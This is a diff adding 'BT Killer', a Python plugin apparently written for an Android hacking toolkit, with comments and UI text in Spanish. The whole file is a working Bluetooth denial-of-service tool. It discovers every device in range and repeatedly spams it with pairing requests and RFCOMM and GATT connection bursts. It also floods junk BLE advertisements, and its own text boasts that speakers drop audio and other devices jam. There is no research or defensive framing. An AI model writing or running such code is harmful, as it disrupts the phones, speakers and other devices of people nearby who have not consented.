@@ -1,0 +1,264 @@
+__id__ = "bt_killer"
+__name__ = "BT Killer"
+__version__ = "1.0.0"
+__author__ = "Ollie Bench"
+__description__ = "Ataque Bluetooth masivo: descubrimiento continuo, spam de emparejamiento, ráfagas de conexión y flood BLE contra todo lo que esté al alcance"
+__icon__ = "rounded:bluetooth_disabled"
+__permissions__ = ["bluetooth", "ble_spam"]
+
+import json
+import threading
+import time
+import random
+
+SPP_UUID = "00001101-0000-1000-8000-00805F9B34FB"
+JUNK_HEX = "00FF00FF00FF00FF00FF00FF00FF00FF00FF00FF00FF00FF00FF00FF"
+
+
+class BtKiller(BasePlugin):
+    def __init__(self):
+        super().__init__()
+        self.stop_event = threading.Event()
+        self.discovery_thread = None
+        self.flood_thread = None
+        self.attack_thread = None
+        self.devices = {}
+        self.stats = {"descubiertos": 0, "bonds": 0, "conexiones": 0, "flood": 0}
+        self.log_lines = []
+        self.running = False
+
+    # ---------- ciclo de vida ----------
+    def on_plugin_load(self):
+        self.add_module(
+            title="BT Killer",
+            description="Kill masivo por saturación: emparejamiento, conexión y flood BLE a todo el alcance",
+            icon="bluetooth_disabled",
+            screen="main",
+            section="BLUETOOTH",
+        )
+
+    def on_plugin_unload(self):
+        self.stop()
+
+    # ---------- utilidades ----------
+    def log(self, msg):
+        self.log_lines.append(time.strftime("%H:%M:%S") + "  " + str(msg))
+        self.log_lines = self.log_lines[-80:]
+        try:
+            self.refresh()
+        except Exception:
+            pass
+
+    def parse_device(self, raw):
+        try:
+            if isinstance(raw, str) and raw.strip().startswith("{"):
+                obj = json.loads(raw)
+            elif isinstance(raw, dict):
+                obj = raw
+            else:
+                obj = {"address": str(raw), "name": str(raw)}
+        except Exception:
+            obj = {"address": str(raw), "name": str(raw)}
+        addr = ""
+        for k in ("address", "mac", "addr", "deviceAddress", "id"):
+            if obj.get(k):
+                addr = str(obj[k])
+                break
+        if not addr and isinstance(raw, str) and ":" in raw:
+            addr = raw.strip()
+        name = str(obj.get("name") or obj.get("deviceName") or "?")
+        return addr.upper(), name
+
+    def int_to_ip(self, n):
+        try:
+            n = int(n)
+            return "%d.%d.%d.%d" % ((n >> 24) & 255, (n >> 16) & 255, (n >> 8) & 255, n & 255)
+        except Exception:
+            return None
+
+    # ---------- hilos de ataque ----------
+    def discovery_loop(self):
+        android = self.api.getAndroid()
+        while not self.stop_event.is_set():
+            try:
+                android.btStartDiscovery(self.on_device_found)
+                self.log("Descubrimiento en marcha (12 s)...")
+            except Exception as e:
+                self.log("Error discovery: %s" % e)
+            for _ in range(60):
+                if self.stop_event.is_set():
+                    return
+                time.sleep(0.2)
+
+    def on_device_found(self, raw):
+        try:
+            addr, name = self.parse_device(raw)
+            if not addr:
+                return
+            if addr not in self.devices:
+                self.stats["descubiertos"] += 1
+            self.devices[addr] = name
+            self.log("Encontrado  %s  (%s)" % (addr, name))
+        except Exception:
+            pass
+
+    def flood_loop(self):
+        android = self.api.getAndroid()
+        delay = max(0.03, float(self.get_setting("flood_delay", 0.08)))
+        while not self.stop_event.is_set():
+            try:
+                android.bleAdvertiseStart(65535, JUNK_HEX, False, False)
+                time.sleep(delay)
+                android.bleAdvertiseStop()
+                self.stats["flood"] += 1
+            except Exception:
+                time.sleep(0.5)
+
+    def attack_loop(self):
+        android = self.api.getAndroid()
+        bond = bool(self.get_setting("atk_bond", True))
+        rfcomm = bool(self.get_setting("atk_rfcomm", True))
+        gatt = bool(self.get_setting("atk_gatt", True))
+        while not self.stop_event.is_set():
+            targets = list(self.devices.keys())
+            if not targets:
+                try:
+                    bonded = android.btBondedDevicesJson()
+                    for raw in json.loads(str(bonded)):
+                        addr, name = self.parse_device(raw)
+                        if addr:
+                            self.devices.setdefault(addr, name)
+                except Exception:
+                    pass
+                targets = list(self.devices.keys())
+            for addr in targets[:24]:
+                if self.stop_event.is_set():
+                    return
+                if bond:
+                    try:
+                        android.btCreateBond(addr)
+                        self.stats["bonds"] += 1
+                    except Exception:
+                        pass
+                if rfcomm:
+                    try:
+                        android.btConnectRfcomm(addr, SPP_UUID, self.on_rfcomm_event)
+                        self.stats["conexiones"] += 1
+                    except Exception:
+                        pass
+                if gatt:
+                    try:
+                        android.gattConnect(addr, self.on_gatt_event)
+                        self.stats["conexiones"] += 1
+                    except Exception:
+                        pass
+                time.sleep(0.05)
+            self.log("Ronda completada sobre %d objetivos" % len(targets))
+            time.sleep(2.0)
+
+    def on_rfcomm_event(self, raw):
+        try:
+            obj = raw if isinstance(raw, dict) else json.loads(str(raw))
+            if obj.get("connected"):
+                self.log("RFCOMM conectado a %s" % obj.get("address"))
+        except Exception:
+            pass
+
+    def on_gatt_event(self, raw):
+        try:
+            obj = raw if isinstance(raw, dict) else json.loads(str(raw))
+            if obj.get("connected"):
+                self.log("GATT conectado a %s" % obj.get("address"))
+        except Exception:
+            pass
+
+    # ---------- control ----------
+    def start(self):
+        self.stop()
+        self.stop_event.clear()
+        self.running = True
+        self.discovery_thread = threading.Thread(target=self.discovery_loop, daemon=True)
+        self.flood_thread = threading.Thread(target=self.flood_loop, daemon=True)
+        self.attack_thread = threading.Thread(target=self.attack_loop, daemon=True)
+        self.discovery_thread.start()
+        self.flood_thread.start()
+        self.attack_thread.start()
+        self.log("ATAQUE MASIVO EN MARCHA")
+
+    def stop(self):
+        self.running = False
+        self.stop_event.set()
+        try:
+            self.api.getAndroid().bleAdvertiseStop()
+        except Exception:
+            pass
+        self.log("Detenido")
+
+    # ---------- UI ----------
+    def screen_main(self, ui, api, state):
+        devices = self.devices
+        rows = []
+        for addr in list(devices.keys())[:30]:
+            name = devices[addr]
+            rows.append(ui.function_row(
+                title=name or addr,
+                description=addr,
+                icon="bluetooth",
+                on_click=None,
+            ))
+        return ui.scaffold(
+            title="BT Killer",
+            content=ui.column([
+                ui.card([
+                    ui.text("Mata por saturación todo el Bluetooth al alcance", "titleMedium"),
+                    ui.text(
+                        "Spam de emparejamiento + ráfagas RFCOMM/GATT a cada dispositivo descubierto "
+                        "+ flood BLE en paralelo. Los altavoces que acepten conexión pierden el audio "
+                        "mientras corre; el resto recibe popups y se atasca.",
+                        "bodySmall",
+                    ),
+                ]),
+                ui.card([
+                    ui.button("Iniciar ataque masivo" if not self.running else "Detener todo",
+                              self.start if not self.running else self.stop,
+                              style="filled" if not self.running else "tonal"),
+                    ui.slider(value=float(self.get_setting("flood_delay", 0.08)),
+                              on_change=self.set_flood_delay,
+                              minimum=0.03, maximum=0.5,
+                              title="Intervalo flood BLE (s)"),
+                    ui.switch(checked=bool(self.get_setting("atk_bond", True)),
+                              on_change=self.toggle_bond,
+                              title="Spam de emparejamiento"),
+                    ui.switch(checked=bool(self.get_setting("atk_rfcomm", True)),
+                              on_change=self.toggle_rfcomm,
+                              title="Ráfagas RFCOMM"),
+                    ui.switch(checked=bool(self.get_setting("atk_gatt", True)),
+                              on_change=self.toggle_gatt,
+                              title="Ráfagas GATT"),
+                ]),
+                ui.card([
+                    ui.text(
+                        "Descubiertos: %d   |   Bonds: %d   |   Conexiones: %d   |   Paquetes BLE: %d"
+                        % (self.stats["descubiertos"], self.stats["bonds"],
+                           self.stats["conexiones"], self.stats["flood"]),
+                        "bodyMedium",
+                    ),
+                ]),
+                ui.card([
+                    ui.text("Objetivos al alcance", "titleMedium"),
+                ] + (rows if rows else [ui.text("Sin dispositivos todavía — pulsa iniciar", "bodySmall")])),
+                ui.card([ui.log_panel("\n".join(self.log_lines[-18:]), max_height=180)]),
+            ], padding=16, spacing=12),
+        )
+
+    def set_flood_delay(self, v):
+        self.set_setting("flood_delay", float(v))
+
+    def toggle_bond(self, v):
+        self.set_setting("atk_bond", bool(v))
+
+    def toggle_rfcomm(self, v):
+        self.set_setting("atk_rfcomm", bool(v))
+
+    def toggle_gatt(self, v):
+        self.set_setting("atk_gatt", bool(v))
